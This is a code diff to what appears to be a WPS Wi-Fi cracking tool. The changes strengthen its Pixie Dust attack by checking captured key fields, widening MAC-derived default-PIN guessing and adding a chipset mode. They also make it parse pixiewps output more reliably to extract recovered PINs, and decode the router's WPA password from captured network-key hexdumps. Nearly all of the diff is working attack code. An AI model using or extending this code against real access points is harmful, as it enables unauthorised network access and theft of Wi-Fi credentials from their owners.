@@ -1795,8 +1795,15 @@ class WPSpin:
             pin = algo_entry['gen'](mac, '')
         else:
             pin = algo_entry['gen'](mac)
-        # Pre-formatted strings (already include checksum digit) -- return as-is
+        # Pre-formatted strings (already include checksum digit).
+        # Verify the checksum digit is correct; silently fix it if not so that
+        # downstream code always sends a valid WPS 8-digit PIN.
         if isinstance(pin, str):
+            if len(pin) == 8 and pin.isdigit():
+                body = int(pin[:7])
+                expected = self.checksum(body)
+                if int(pin[7]) != expected:
+                    pin = pin[:7] + str(expected)
             return pin
         pin = pin % 10000000
         pin = str(pin) + str(self.checksum(pin))
@@ -3370,9 +3377,14 @@ class WPSVulnEngine:
                 seen.add(p)
                 result.append(p)
 
-        # 1. OUI-specific MAC-derived algorithms (highest value)
+        # 1. OUI-specific MAC-derived algorithms (highest value).
+        # Include both ALGO_MAC and ALGO_MACSN — both produce a deterministic
+        # PIN derived from the MAC address (ALGO_MACSN additionally folds in a
+        # serial-number field which defaults to '' here, giving the same
+        # accuracy as ALGO_MAC for OUI-matched entries).
+        _mac_modes = (self._gen.ALGO_MAC, self._gen.ALGO_MACSN)
         for aid in suggested_ids:
-            if (self._gen.algos.get(aid, {}).get('mode') == self._gen.ALGO_MAC
+            if (self._gen.algos.get(aid, {}).get('mode') in _mac_modes
                     and aid not in self._GENERIC_ALGO_IDS):
                 try:
                     _add(self._gen.generate(aid, bssid))
@@ -3412,10 +3424,26 @@ class WPSVulnEngine:
 
 
 def get_hex(line):
+    """Extract hex bytes from a wpa_supplicant hexdump line.
+
+    Expected format:
+        WPS: <field_name> - hexdump(len=N): XX XX XX XX ...
+
+    Uses rfind(':') to locate the colon that separates the field descriptor
+    from the actual hex bytes.  This is immune to extra colons that can appear
+    in field labels, MAC addresses or debug markers in some wpa_supplicant builds.
+    The result is validated to contain only hex characters so that garbage lines
+    (e.g. offset markers like ':00000000:') are silently discarded.
+    """
     try:
-        a = line.split(':', 3)
-        return a[2].replace(' ', '').upper()
-    except IndexError:
+        idx = line.rfind(':')
+        if idx == -1:
+            return ''
+        hexdata = line[idx + 1:].replace(' ', '').upper()
+        if hexdata and all(c in '0123456789ABCDEF' for c in hexdata):
+            return hexdata
+        return ''
+    except Exception:
         return ''
 
 
@@ -3441,35 +3469,55 @@ class PixiewpsData:
         self.__init__()
 
     def got_all(self):
-        """True when all fields required for a standard Pixie Dust attack are present."""
-        return (self.pke and self.pkr and self.e_nonce and self.authkey
-                and self.e_hash1 and self.e_hash2)
+        """True when all fields required for a standard Pixie Dust attack are
+        present AND have the correct byte length.
+
+        Length requirements (per WPS spec):
+          PKE / PKR  : 192 bytes (Diffie-Hellman public keys)
+          E-Nonce    :  16 bytes (Enrollee nonce)
+          AuthKey    :  32 bytes (HMAC-SHA-256 key)
+          E-Hash1/2  :  32 bytes (HMAC-SHA-256 commitments)
+        """
+        return (len(self.pke)     == 192 * 2
+                and len(self.pkr)     == 192 * 2
+                and len(self.e_nonce) ==  16 * 2
+                and len(self.authkey) ==  32 * 2
+                and len(self.e_hash1) ==  32 * 2
+                and len(self.e_hash2) ==  32 * 2)
 
     def partial_ok(self) -> bool:
-        """True when the minimum fields for a partial Pixie Dust attempt exist.
+        """True when the minimum fields for a partial Pixie Dust attempt exist
+        and are the correct length.
 
-        A partial attempt needs at minimum PKE + E-Hash1 + E-Hash2.
-        Some pixiewps modes (particularly for Ralink/MediaTek chipsets) can
-        recover the PIN from just these three fields when the AP uses a weak
-        RNG.  This is attempted as a fallback when got_all() is False.
+        A partial attempt needs at minimum PKE + E-Hash1 + E-Hash2 (all
+        valid-length).  Some pixiewps modes (particularly for Ralink/MediaTek
+        chipsets) can recover the PIN from just these three fields when the AP
+        uses a weak RNG.  This is attempted as a fallback when got_all() is
+        False.
         """
-        return bool(self.pke and self.e_hash1 and self.e_hash2)
+        return (len(self.pke)     == 192 * 2
+                and len(self.e_hash1) ==  32 * 2
+                and len(self.e_hash2) ==  32 * 2)
 
     def missing_critical(self) -> List[str]:
-        """Return a list of critical-path field names that are still missing.
+        """Return a list of critical-path field names that are still absent or
+        have an incorrect byte length.
 
         Used by __runPixiewps to explain partial-data failures and give the
         operator actionable advice about which fields could not be extracted.
+        Lengths are checked against the WPS specification:
+          PKE/PKR = 192 B, E-Nonce/R-Nonce = 16 B, AuthKey/E-Hash* = 32 B.
         """
         must = [
-            ('PKE',     self.pke),
-            ('PKR',     self.pkr),
-            ('E-Hash1', self.e_hash1),
-            ('E-Hash2', self.e_hash2),
-            ('AuthKey', self.authkey),
-            ('E-Nonce', self.e_nonce),
+            ('PKE',     self.pke,     192 * 2),
+            ('PKR',     self.pkr,     192 * 2),
+            ('E-Hash1', self.e_hash1,  32 * 2),
+            ('E-Hash2', self.e_hash2,  32 * 2),
+            ('AuthKey', self.authkey,  32 * 2),
+            ('E-Nonce', self.e_nonce,  16 * 2),
         ]
-        return [name for name, val in must if not val]
+        return [name for name, val, expected_len in must
+                if not val or len(val) != expected_len]
 
     def get_pixie_cmd(self, full_range=False, mode=None):
         """Build a pixiewps command string.
@@ -3517,19 +3565,19 @@ class PixiewpsData:
     def summary(self) -> str:
         """Return a colour-coded summary of collected vs missing Pixie Dust fields.
 
-        Critical fields (PKE, E-Hash1/2, AuthKey, E-Nonce) are marked with ✓/✗;
-        optional fields (PKR, R-Nonce, E-S1/2) are shown separately so the
+        Critical fields (PKE, PKR, E-Hash1/2, AuthKey, E-Nonce) are marked ✓/✗;
+        optional fields (R-Nonce, E-S1, E-S2) are shown separately so the
         operator can immediately see whether a partial or full attack is viable.
         """
         critical = [
             ('PKE',     self.pke),
+            ('PKR',     self.pkr),
             ('E-Hash1', self.e_hash1),
             ('E-Hash2', self.e_hash2),
             ('AuthKey', self.authkey),
             ('E-Nonce', self.e_nonce),
         ]
         optional = [
-            ('PKR',     self.pkr),
             ('R-Nonce', self.r_nonce),
             ('E-S1',    self.e_s1),
             ('E-S2',    self.e_s2),
@@ -3814,7 +3862,11 @@ class Companion:
                 except (IndexError, ValueError, AttributeError):
                     pass
             elif 'Received WSC_NACK' in line:
-                self.connection_status.status = 'WSC_NACK'
+                # Guard: never overwrite a GOT_PSK status — the AP can
+                # occasionally send a late NACK that races with the Network Key
+                # delivery on older wpa_supplicant builds.
+                if self.connection_status.status != 'GOT_PSK':
+                    self.connection_status.status = 'WSC_NACK'
                 if pixiemode:
                     print(f'{info} WSC NACK received -- Pixie Dust crypto data captured (expected)')
                 else:
@@ -3888,9 +3940,28 @@ class Companion:
                         print(p_status + ' E-S2     : {}'.format(val))
             elif 'Network Key' in line and 'hexdump' in line:
                 self.connection_status.status = 'GOT_PSK'
-                try:
-                    self.connection_status.wpa_psk = bytes.fromhex(get_hex(line)).decode('utf-8', errors='replace')
-                except ValueError:
+                raw_hex = get_hex(line)
+                if raw_hex:
+                    try:
+                        raw_bytes = bytes.fromhex(raw_hex)
+                    except ValueError:
+                        raw_bytes = b''
+                    if raw_bytes:
+                        # Decode chain: UTF-8 → Latin-1 → raw hex string
+                        # WPA-PSK passwords are printable ASCII in practice,
+                        # but ISP-provisioned APs sometimes use Latin-1 glyphs
+                        # or raw byte keys; preserve them without data loss.
+                        try:
+                            self.connection_status.wpa_psk = raw_bytes.decode('utf-8')
+                        except UnicodeDecodeError:
+                            try:
+                                self.connection_status.wpa_psk = raw_bytes.decode('latin-1')
+                            except UnicodeDecodeError:
+                                # Last resort: keep as hex string (raw key material)
+                                self.connection_status.wpa_psk = raw_hex
+                    else:
+                        self.connection_status.wpa_psk = ''
+                else:
                     self.connection_status.wpa_psk = ''
         elif ': State: ' in line:
             if '-> SCANNING' in line:
@@ -4021,6 +4092,34 @@ class Companion:
                                stderr=subprocess.STDOUT, encoding='utf-8', errors='replace')
             might = False
             pin   = None
+
+            def _extract_pin_from_line(ln: str):
+                """Pull the PIN value from a pixiewps output line.
+
+                pixiewps uses several output formats across versions:
+                  [+] WPS pin: 12345670
+                  [+] WPS PIN found: 12345670
+                  WPS pin found: 12345670
+                  PIN: 12345670
+                Returns the raw digit string, or None if not found.
+                """
+                sl = ln.lower()
+                # All known variants contain 'pin' followed by a colon somewhere
+                if 'pin' not in sl:
+                    return None
+                # Try splitting on the last colon (most reliable across formats)
+                candidate = ln.split(':')[-1].strip()
+                _bad = {'<empty>', '', 'none', 'not found', 'n/a'}
+                if candidate.lower() in _bad:
+                    return "''"   # empty-PIN sentinel used by some APs
+                # Accept 4, 7 or 8 digit strings (pixiewps may emit either)
+                if re.match(r'^\d{4}$|^\d{7,8}$', candidate):
+                    # Normalise to 8 digits for 7-digit candidates
+                    if len(candidate) == 7:
+                        candidate = candidate + str(WPSpin.checksum(int(candidate)))
+                    return candidate
+                return None
+
             for raw_ln in r.stdout.splitlines():
                 ln = _clean_output(raw_ln.rstrip())
                 if not ln:
@@ -4029,24 +4128,37 @@ class Companion:
                 if 'might' in sl and 'vulnerable' in sl:
                     might = True
                     print(f'{warn} pixiewps: AP may be vulnerable -- retry with --force (-F flag)')
-                elif 'wps pin not found' in sl:
-                    print(f'{info} pixiewps: WPS pin not found for this mode')
-                elif '[+]' in ln and 'wps pin' in sl:
+                elif 'wps pin not found' in sl or 'pin not found' in sl:
+                    print(f'{info} pixiewps: WPS PIN not found for this mode')
+                elif ('[+]' in ln and ('wps pin' in sl or 'pin found' in sl)):
                     print(f'{ok} {ln.strip()}')
                     if pin is None:
-                        p = ln.split(':')[-1].strip()
-                        pin = p if p not in ('<empty>', '', 'None') else "''"
+                        pin = _extract_pin_from_line(ln)
+                elif ('wps pin' in sl or 'pin found' in sl) and ':' in ln:
+                    # Some pixiewps builds omit the [+] prefix
+                    if pin is None:
+                        _p = _extract_pin_from_line(ln)
+                        if _p:
+                            pin = _p
+                            print(f'{ok} {ln.strip()}')
                 elif ln.strip().startswith('['):
                     print(f'    {ln.strip()}')
                 else:
                     print(f'    {ln.strip()}')
-            if r.returncode == 0 and pin is None:
+
+            # Fallback: re-scan raw output once more with looser criteria
+            # in case the line was filtered or formatted unexpectedly
+            if pin is None:
                 for raw_ln in r.stdout.splitlines():
-                    ln = _clean_output(raw_ln)
-                    if '[+]' in ln and 'wps pin' in ln.lower():
-                        p = ln.split(':')[-1].strip()
-                        pin = p if p not in ('<empty>', '', 'None') else "''"
-                        break
+                    ln = _clean_output(raw_ln.rstrip())
+                    sl = ln.lower()
+                    if ('pin' in sl and ':' in ln
+                            and ('[+]' in ln or 'found' in sl or 'wps pin' in sl)):
+                        _p = _extract_pin_from_line(ln)
+                        if _p:
+                            pin = _p
+                            break
+
             return pin, might
 
         # Pre-flight: verify we have enough data to attempt a Pixie Dust crack
@@ -4070,17 +4182,29 @@ class Companion:
             return pin
 
         # Pass 2: chipset-specific modes
-        _MLABELS = {1: 'Ralink/MediaTek', 2: 'Broadcom', 3: 'Realtek/Ralink-2'}
+        # Mode 1 = Ralink/MediaTek, 2 = Broadcom, 3 = Realtek/Ralink-2,
+        # 4 = Atheros/Qualcomm  (added for QCA-based routers)
+        _MLABELS = {
+            1: 'Ralink/MediaTek',
+            2: 'Broadcom',
+            3: 'Realtek/Ralink-2',
+            4: 'Atheros/Qualcomm',
+        }
         chipset_hint = _chipset_mode_hint(self._current_bssid)
         if chipset_hint:
-            lbl = _MLABELS[chipset_hint]
+            lbl = _MLABELS.get(chipset_hint, f'mode-{chipset_hint}')
             print(f'{info} OUI -> suspected {lbl} chipset -- trying mode {chipset_hint} first')
             _ordered_modes = (
                 [(chipset_hint, lbl)] +
-                [(m, _MLABELS[m]) for m in (3, 1, 2) if m != chipset_hint]
+                [(m, _MLABELS[m]) for m in (3, 1, 2, 4) if m != chipset_hint]
             )
         else:
-            _ordered_modes = [(3, 'Realtek/Ralink-2'), (1, 'Ralink/MediaTek'), (2, 'Broadcom')]
+            _ordered_modes = [
+                (3, 'Realtek/Ralink-2'),
+                (1, 'Ralink/MediaTek'),
+                (2, 'Broadcom'),
+                (4, 'Atheros/Qualcomm'),
+            ]
 
         for mode, label in _ordered_modes:
             print(f'{info} Trying chipset mode {mode} ({label})...')
@@ -4324,7 +4448,7 @@ class Companion:
                       f'AP may be unreachable or rate-limiting.')
                 self.connection_status.status = 'WPS_FAIL'
                 break
-            ready, _, _ = _select.select([self.wpas.stdout], [], [], 0.5)
+            ready, _, _ = _select.select([self.wpas.stdout], [], [], 0.1)
             if not ready:
                 continue
             res = self.__handle_wpas(pixiemode=pixiemode, pbc_mode=pbc_mode, verbose=verbose)
